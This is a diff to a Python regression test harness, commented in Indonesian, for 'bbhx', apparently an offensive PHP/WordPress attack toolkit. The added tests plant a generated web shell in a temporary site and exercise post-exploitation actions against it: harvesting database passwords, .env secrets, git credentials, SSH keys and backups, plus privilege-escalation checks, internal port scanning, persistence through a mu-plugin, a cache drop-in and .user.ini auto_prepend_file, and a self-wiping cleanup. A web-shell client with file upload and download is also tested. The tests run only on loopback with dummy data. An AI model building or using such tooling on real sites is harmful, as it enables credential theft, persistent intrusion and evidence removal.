@@ -2,7 +2,7 @@
 """bbhx hybrid regression test harness (stdlib-only, lintas OS).
 
 Ngikutin cakupan yang dulu dites manual pakai PowerShell (run_proxy_test.ps1):
-  - selftest teks + JSON (70 cek)
+  - selftest teks + JSON (76 cek)
   - doctor (Python + engine PHP)
   - CLI pass-through Python -> PHP (JSON sama dengan php bbhx.php)
   - JSON exit awal (cmd tanpa --cmd, tanpa URL, lane error, proxy invalid)
@@ -12,6 +12,9 @@ Ngikutin cakupan yang dulu dites manual pakai PowerShell (run_proxy_test.ps1):
       C. --rotate-ua --delay 100 langsung
       D. proxy mati -> JSON ok=false + exit 1
   - menu interaktif Python via pipe (banner sekali, opsi lanjutan proxy/stealth/timeout/ua)
+  - swarm (multi-target, proxy pool, retry, resume, auto-lane)
+  - post-exploit action (harvest/privesc/pivot/persist/cleanup/wipe) via php -S + payload shell v4
+  - tty Python (dummy shell handler: verify, --cmd, pipe cd/upload/download, state file, history)
 
 Pakai:
     python tools/hybrid_regression.py
@@ -19,9 +22,12 @@ Pakai:
 
 from __future__ import annotations
 
+import base64
 import http.client
 import json
 import os
+import re
+import shlex
 import shutil
 import socket
 import subprocess
@@ -195,6 +201,82 @@ class _ProxyHandler(BaseHTTPRequestHandler):
     do_GET = do_POST = do_HEAD = _handle
 
 
+class _ShellHandler(BaseHTTPRequestHandler):
+    """Dummy shell v4 (buat tes tty Python): verify php, cmd, upload multipart, download."""
+    protocol_version = "HTTP/1.1"
+
+    def log_message(self, *a: Any) -> None:
+        pass
+
+    def _send(self, code: int, body: bytes, ctype: str = "text/plain; charset=utf-8") -> None:
+        self.send_response(code)
+        self.send_header("Content-Type", ctype)
+        self.send_header("Content-Length", str(len(body)))
+        self.end_headers()
+        self.wfile.write(body)
+
+    def _do(self) -> None:
+        u = urllib.parse.urlsplit(self.path)
+        q = urllib.parse.parse_qs(u.query, keep_blank_values=True)
+        act = (q.get("bbhx") or [""])[0]
+        length = int(self.headers.get("Content-Length") or 0)
+        body = self.rfile.read(length) if length > 0 else b""
+        srv = self.server
+        with srv.log_lock:  # type: ignore[attr-defined]
+            srv.log.append({"method": self.command, "path": self.path, "act": act, "t": time.time()})  # type: ignore[attr-defined]
+        if act == "php":
+            raw = (q.get("c") or [""])[0]
+            try:
+                code = base64.b64decode(raw).decode("utf-8", errors="replace")
+            except Exception:
+                code = ""
+            m = re.search(r"echo '([A-Za-z0-9_]+)'", code)
+            self._send(200, (m.group(1) if m else "").encode("utf-8"))
+            return
+        if act == "cmd":
+            c = (q.get("c") or [""])[0]
+            cwd = (q.get("cwd") or [""])[0] or "/home/tty"
+            cs = c.strip()
+            if cs in ("pwd", "cd"):
+                out = cwd + "\n"
+            elif cs.startswith("cd ") and "&&" in cs:
+                try:
+                    parts = shlex.split(cs)
+                    cwd = parts[1]
+                except Exception:
+                    pass
+                out = cwd + "\n"
+            elif cs.startswith("echo "):
+                out = cs[len("echo "):] + "\n"
+            else:
+                out = "ran:" + c + "\n"
+            self._send(200, out.encode("utf-8"))
+            return
+        if act == "download":
+            f = (q.get("f") or [""])[0]
+            if not f:
+                self._send(404, b"not found")
+                return
+            self._send(200, b"REMOTE-BYTES:" + f.encode("utf-8"))
+            return
+        if act == "upload":
+            head = body[:800].decode("latin-1", errors="replace")
+            m = re.search(r'filename="([^"]*)"', head)
+            name = m.group(1) if m else ""
+            he = body.find(b"\r\n\r\n")
+            ts = body.rfind(b"\r\n--")
+            data = body[he + 4:ts] if (he >= 0 and ts > he) else b""
+            d = (q.get("d") or [""])[0] or "/"
+            with srv.log_lock:  # type: ignore[attr-defined]
+                srv.uploads.append({"dir": d, "name": name, "size": len(data)})  # type: ignore[attr-defined]
+            j = json.dumps({"ok": True, "path": d.rstrip("/") + "/" + name, "size": len(data)})
+            self._send(200, j.encode("utf-8"), "application/json")
+            return
+        self._send(200, b"ok")
+
+    do_GET = do_POST = _do
+
+
 def _start_server(handler: type[BaseHTTPRequestHandler]) -> tuple[_Server, int]:
     srv = _Server(("127.0.0.1", 0), handler)
     srv.log = []  # type: ignore[attr-defined]
@@ -228,29 +310,36 @@ def main() -> int:
     proxy, proxy_port = _start_server(_ProxyHandler)
     proxy2, proxy2_port = _start_server(_ProxyHandler)
     php_srv, php_port = _start_server(_PhpApacheHandler)
+    shell_srv, shell_port = _start_server(_ShellHandler)
+    shell_srv.uploads = []  # type: ignore[attr-defined]
     site_url = f"http://127.0.0.1:{site_port}"
     php_url = f"http://127.0.0.1:{php_port}"
     proxy_host = f"127.0.0.1:{proxy_port}"
     proxy_url = f"http://{proxy_host}"
     proxy2_host = f"127.0.0.1:{proxy2_port}"
     proxy2_url = f"http://{proxy2_host}"
-    print(f"site={site_url} php={php_url} proxy={proxy_url} proxy2={proxy2_url}")
+    shell_base = f"http://127.0.0.1:{shell_port}"
+    shell_url = shell_base + "/shell.php"
+    print(f"site={site_url} php={php_url} proxy={proxy_url} proxy2={proxy2_url} shell={shell_base}")
     print("=" * 72)
     swarm_tmp = tempfile.mkdtemp(prefix="bbhx_swarm_")
+    php_srv_proc: subprocess.Popen[bytes] | None = None
+    post_tmp = tempfile.mkdtemp(prefix="bbhx_post_")
+    state_file_cleanup: list[str] = []
     try:
         # ---- 1. selftest teks
         rc, out, err, ms = run_cli(["selftest", "--no-color"], timeout=180)
         plus, minus = out.count("[+]"), out.count("[-]")
-        check("selftest teks 70 hijau", rc == 0 and plus == 70 and minus == 0,
+        check("selftest teks 76 hijau", rc == 0 and plus == 76 and minus == 0,
               f"exit={rc} plus={plus} minus={minus} {int(ms)}ms")
 
         # ---- 2. selftest JSON
         rc, out, err, ms = run_cli(["selftest", "--json"], timeout=180)
         j = parse_json(out)
         st = (j or {}).get("selftest") or {}
-        check("selftest --json ok=true total=70 failed=0",
+        check("selftest --json ok=true total=76 failed=0",
               rc == 0 and j is not None and j.get("ok") is True
-              and st.get("total") == 70 and st.get("failed") == 0,
+              and st.get("total") == 76 and st.get("failed") == 0,
               f"exit={rc} ok={(j or {}).get('ok')} total={st.get('total')} failed={st.get('failed')}")
 
         # ---- 3. doctor
@@ -558,14 +647,218 @@ def main() -> int:
             pass
         check("swarm parse args: --lane/--workers/--retries/--timeout/opsi asing/file hilang ditolak",
               bad_ok, "; ".join(bad_detail))
+
+        # ---- 9. post-exploit (harvest/privesc/pivot/persist/cleanup/wipe) via php -S + payload shell v4
+        php = find_php()
+        if php:
+            post_site = os.path.join(post_tmp, "site")
+            os.makedirs(os.path.join(post_site, "wp-content", "mu-plugins"), exist_ok=True)
+            os.makedirs(os.path.join(post_site, ".git"), exist_ok=True)
+            with open(os.path.join(post_site, "wp-config.php"), "w", encoding="utf-8") as fh:
+                fh.write("<?php\ndefine('DB_NAME','wptest');\ndefine('DB_USER','u');\ndefine('DB_PASSWORD','p');"
+                         "define('DB_HOST','127.0.0.1');\n$table_prefix='wp_';\n/* That's all, stop editing! */\n")
+            with open(os.path.join(post_site, ".env"), "w", encoding="utf-8") as fh:
+                fh.write("APP_ENV=prod\nSTRIPE_SECRET=sk_test_abc\n")
+            with open(os.path.join(post_site, ".git", "config"), "w", encoding="utf-8") as fh:
+                fh.write('[remote "origin"]\n\turl = https://user:p4ss@github.com/org/repo.git\n')
+            with open(os.path.join(post_site, "id_rsa"), "w", encoding="utf-8") as fh:
+                fh.write("-----BEGIN OPENSSH PRIVATE KEY-----\nabc\n-----END OPENSSH PRIVATE KEY-----\n")
+            with open(os.path.join(post_site, "backup.sql"), "w", encoding="utf-8") as fh:
+                fh.write("SELECT 1;\n")
+            with open(os.path.join(post_site, "extra.txt"), "w", encoding="utf-8") as fh:
+                fh.write("x")
+            p_site_php = post_site.replace("\\", "/") + "/shell.php"
+            gen_code = ("require " + json.dumps(os.path.join(ROOT, "lib", "core.php").replace("\\", "/")) + ";"
+                        "require " + json.dumps(os.path.join(ROOT, "lib", "shell.php").replace("\\", "/")) + ";"
+                        "file_put_contents(" + json.dumps(p_site_php) + ", shell_code(''));")
+            subprocess.run([php, "-r", gen_code], cwd=ROOT, capture_output=True, timeout=30)
+            post_port = free_port()
+            php_srv_proc = subprocess.Popen(
+                [php, "-S", f"127.0.0.1:{post_port}", "-t", post_site], cwd=post_site,
+                stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+            ready = False
+            for _ in range(60):
+                try:
+                    s = socket.create_connection(("127.0.0.1", post_port), timeout=0.2)
+                    s.close()
+                    ready = True
+                    break
+                except OSError:
+                    time.sleep(0.1)
+            post_url = f"http://127.0.0.1:{post_port}"
+            post_shell = post_url + "/shell.php"
+
+            def post_action(action: str, extra: list[str] | None = None, timeout: int = 60) -> tuple[int, dict | None, str]:
+                rc0, out0, err0, _ = run_cli(
+                    ["wp", "-u", post_url, action, "--shell-url", post_shell, "--json", "--timeout", "20"] + (extra or []),
+                    timeout=timeout)
+                return rc0, parse_json(out0), out0 or err0
+
+            if not ready or not os.path.isfile(os.path.join(post_site, "shell.php")):
+                check("post-exploit: php -S + payload shell v4 siap", False, f"ready={ready} php={php}")
+            else:
+                rc_h, jh, _ = post_action("harvest")
+                hv = (jh or {}).get("harvest") or {}
+                hpaths = [str(e.get("path", "")).replace("\\", "/") for e in (hv.get("env") or [])]
+                kpaths = [str(e.get("path", "")).replace("\\", "/") for e in (hv.get("keys") or [])]
+                g0 = (hv.get("git") or [{}])[0]
+                harvest_ok = (rc_h == 0 and (jh or {}).get("ok") is True and hv.get("ok") is True
+                              and bool((hv.get("wp_config") or {}).get("found"))
+                              and (hv.get("wp_config") or {}).get("table_prefix") == "wp_"
+                              and ((hv.get("wp_config") or {}).get("secrets") or {}).get("DB_PASSWORD") == "p"
+                              and len(hpaths) == 1 and hpaths[0].endswith("/.env")
+                              and (hv.get("env") or [{}])[0].get("vars", {}).get("STRIPE_SECRET") == "sk_test_abc"
+                              and bool(g0.get("has_credentials")) and "user:***@" in ",".join(g0.get("remotes") or [])
+                              and "p4ss" not in ",".join(g0.get("remotes") or [])
+                              and len(kpaths) == 1 and bool((hv.get("keys") or [{}])[0].get("private"))
+                              and any(str(b.get("path", "")).replace("\\", "/").endswith("/backup.sql") for b in (hv.get("backups") or [])))
+                check("post-exploit harvest: wp-config/DB secrets, .env, .git creds (dimask), key, backup", harvest_ok,
+                      f"exit={rc_h} ok={(jh or {}).get('ok')} env={hpaths} keys={kpaths} git={g0.get('remotes')}")
+
+                rc_p, jp, _ = post_action("privesc")
+                pv = (jp or {}).get("privesc") or {}
+                privesc_ok = (rc_p == 0 and (jp or {}).get("ok") is True and bool(pv.get("user"))
+                              and "wp-config.php writable (bisa edit define / inject)" in (pv.get("potentials") or [])
+                              and isinstance(pv.get("suid"), list) and isinstance(pv.get("env_secrets"), dict))
+                check("post-exploit privesc: user + checklist + wp-config writable", privesc_ok,
+                      f"exit={rc_p} ok={(jp or {}).get('ok')} user={pv.get('user')} pot={pv.get('potentials')}")
+
+                rc_v, jv, _ = post_action("pivot", ["--ports", "1", "--no-meta"], timeout=60)
+                vv = (jv or {}).get("pivot") or {}
+                pivot_ok = (rc_v == 0 and (jv or {}).get("ok") is True
+                            and "127.0.0.1" in (vv.get("targets") or []) and vv.get("ports") == [1]
+                            and isinstance(vv.get("open"), list) and isinstance(vv.get("metadata"), list)
+                            and vv.get("metadata") == [] and "elapsed_ms" in vv)
+                check("post-exploit pivot (--ports 1 --no-meta): loopback scan + struktur JSON", pivot_ok,
+                      f"exit={rc_v} ok={(jv or {}).get('ok')} targets={vv.get('targets')} open={vv.get('open')}")
+
+                rc_pe, jpe, _ = post_action("persist", ["--op", "mu,dropin,ini"])
+                pev = (jpe or {}).get("persist") or {}
+                modes = {it.get("mode"): bool(it.get("ok")) for it in (pev.get("installed") or [])}
+                mu_f = os.path.join(post_site, "wp-content", "mu-plugins", "bbhx-persist.php")
+                dp_f = os.path.join(post_site, "wp-content", "advanced-cache.php")
+                ini_f = os.path.join(post_site, ".user.ini")
+                persist_ok = (rc_pe == 0 and (jpe or {}).get("ok") is True and pev.get("ok") is True
+                              and modes.get("mu") and modes.get("dropin") and modes.get("user.ini")
+                              and os.path.isfile(mu_f) and os.path.isfile(dp_f) and os.path.isfile(ini_f)
+                              and "bbhx-persist" in open(dp_f, encoding="utf-8").read()
+                              and "auto_prepend_file=" in open(ini_f, encoding="utf-8").read())
+                check("post-exploit persist (--op mu,dropin,ini): mu-plugin + drop-in + .user.ini", persist_ok,
+                      f"exit={rc_pe} ok={(jpe or {}).get('ok')} modes={modes}")
+
+                rc_c0, jc0, _ = post_action("cleanup")
+                cleanup_guard_ok = (rc_c0 == 1 and (jc0 or {}).get("ok") is False
+                                    and "--force" in ((jc0 or {}).get("error") or "")
+                                    and os.path.isfile(mu_f))
+                rc_c, jc, _ = post_action("cleanup", ["--force", "--paths", "extra.txt"])
+                cv = (jc or {}).get("cleanup") or {}
+                cwhat = {it.get("what"): bool(it.get("ok")) for it in (cv.get("items") or [])}
+                cleanup_ok = (cleanup_guard_ok and rc_c == 0 and (jc or {}).get("ok") is True and cv.get("ok") is True
+                              and cv.get("failed") == 0 and not cv.get("wipe")
+                              and not os.path.exists(mu_f) and not os.path.exists(dp_f) and not os.path.exists(ini_f)
+                              and not os.path.exists(os.path.join(post_site, "extra.txt"))
+                              and cwhat.get("mu-plugin") and cwhat.get("dropin") and cwhat.get("user.ini") and cwhat.get("file"))
+                check("post-exploit cleanup: tanpa --force ditolak; --force hapus persist + --paths", cleanup_ok,
+                      f"guard=exit{rc_c0}/{(jc0 or {}).get('ok')}/{(jc0 or {}).get('error')} exit={rc_c} what={cwhat}")
+
+                rc_w, jw, _ = post_action("wipe", ["--force"])
+                wv = (jw or {}).get("wipe") or {}
+                wipe_ok = (rc_w == 0 and (jw or {}).get("ok") is True and wv.get("ok") is True
+                           and wv.get("wipe") is True and wv.get("self_deleted") is True
+                           and not os.path.exists(os.path.join(post_site, "shell.php")))
+                check("post-exploit wipe --force: self_deleted=true + shell.php terhapus", wipe_ok,
+                      f"exit={rc_w} ok={(jw or {}).get('ok')} self_deleted={wv.get('self_deleted')}")
+        else:
+            print("[SKIP] post-exploit: PHP gak ketemu")
+
+        # ---- 10. tty Python (dummy shell handler)
+        sys.path.insert(0, ROOT)
+        from bbhxlib import tty as tty_mod  # noqa: E402
+
+        rc, out, err, ms = run_cli(["tty", "--help"], timeout=30)
+        check("tty --help", rc == 0 and "bbhx tty" in out and "--cmd" in out and "--shell" in out, f"exit={rc}")
+
+        rc, out, err, ms = run_cli(["tty", "-u", shell_base, "--shell", shell_url, "--cmd", "echo TTY_OK",
+                                    "--no-color"], timeout=30)
+        check("tty --cmd: verify shell + jalanin satu command", rc == 0 and "TTY_OK" in out,
+              f"exit={rc} out={out.strip()[:80]} err={err.strip()[:80]}")
+
+        up_f = os.path.join(post_tmp, "up.txt").replace("\\", "/")
+        down_f = os.path.join(post_tmp, "down.bin").replace("\\", "/")
+        hist_f = os.path.join(post_tmp, "tty_hist.txt").replace("\\", "/")
+        with open(up_f, "w", encoding="utf-8") as fh:
+            fh.write("UPLOAD-DATA-42")
+        tty_in = ("echo halo tty\n"
+                  f"upload {up_f} /tmp/remote\n"
+                  f"download /etc/motd {down_f}\n"
+                  "cd /srv/www\n"
+                  "pwd\n"
+                  "history\n"
+                  "exit\n")
+        up0 = len(shell_srv.uploads)  # type: ignore[attr-defined]
+        rc, out, err, ms = run_cli(["tty", "-u", shell_base, "--shell", shell_url, "--no-raw",
+                                    "--history", hist_f, "--no-color"], input_text=tty_in, timeout=60)
+        ups = shell_srv.uploads[up0:]  # type: ignore[attr-defined]
+        down_data = open(down_f, "rb").read() if os.path.isfile(down_f) else b""
+        hist_txt = open(hist_f, encoding="utf-8").read() if os.path.isfile(hist_f) else ""
+        pipe_ok = (rc == 0 and "halo tty" in out
+                   and len(ups) == 1 and ups[0].get("name") == "up.txt" and ups[0].get("size") == 14
+                   and ups[0].get("dir") == "/tmp/remote" and "up.txt -> /tmp/remote/up.txt" in out
+                   and down_data == b"REMOTE-BYTES:/etc/motd" and "down.bin" in out
+                   and "/srv/www" in out and "bye" in out
+                   and "echo halo tty" in hist_txt and "cd /srv/www" in hist_txt)
+        check("tty interaktif (pipe): cd persisten, upload multipart, download, history, exit", pipe_ok,
+              f"exit={rc} uploads={ups} down={down_data[:30]!r} hist_lines={len(hist_txt.splitlines())}")
+
+        # state file -> shell.url (tanpa --shell)
+        sf = tty_mod.state_file(shell_base)
+        state_file_cleanup.append(sf)
+        with open(sf, "w", encoding="utf-8") as fh:
+            json.dump({"shell": {"url": shell_url}}, fh)
+        rc, out, err, ms = run_cli(["tty", "-u", shell_base, "--cmd", "echo STATE_OK", "--no-color"], timeout=30)
+        check("tty resolve shell dari state file (shell.url)", rc == 0 and "STATE_OK" in out,
+              f"exit={rc} out={out.strip()[:60]} err={err.strip()[:80]}")
+
+        dead_tty = free_port()
+        rc, out, err, ms = run_cli(["tty", "--shell", f"http://127.0.0.1:{dead_tty}/shell.php", "--cmd", "id",
+                                    "--retries", "1", "--timeout", "1", "--no-color"], timeout=30)
+        check("tty shell mati: exit 1 + pesan jelas", rc == 1 and "tty:" in err and "gak merespons" in err,
+              f"exit={rc} err={err.strip()[:100]}")
+
+        bad_tty = 0
+        for argv in (["--timeout", "abc"], ["--os", "ngawur"], ["--bogus"], ["--retries", "0"], ["--shell"]):
+            try:
+                tty_mod.parse_tty_args(argv)
+                bad_tty += 1
+            except tty_mod.TtyArgError:
+                pass
+        unit_ok = (bad_tty == 0 and tty_mod._extract_path("pwd: /x\n/home/u\n") == "/home/u"
+                   and tty_mod._extract_path("'pwd' is not recognized\r\nC:\\Users\\x\r\n") == "C:\\Users\\x"
+                   and tty_mod._extract_path("sh: cd: no such file") == "")
+        check("tty unit: parse arg invalid ditolak + _extract_path posix/win", unit_ok, f"bad_lolos={bad_tty}")
     finally:
-        for srv in (site, proxy, proxy2, php_srv):
+        for srv in (site, proxy, proxy2, php_srv, shell_srv):
             try:
                 srv.shutdown()
                 srv.server_close()
             except Exception:
                 pass
+        if php_srv_proc is not None:
+            try:
+                php_srv_proc.terminate()
+                php_srv_proc.wait(timeout=5)
+            except Exception:
+                try:
+                    php_srv_proc.kill()
+                except Exception:
+                    pass
+        for sfp in state_file_cleanup:
+            try:
+                os.remove(sfp)
+            except OSError:
+                pass
         shutil.rmtree(swarm_tmp, ignore_errors=True)
+        shutil.rmtree(post_tmp, ignore_errors=True)
 
     passed = sum(1 for _, ok, _ in RESULTS if ok)
     failed = len(RESULTS) - passed
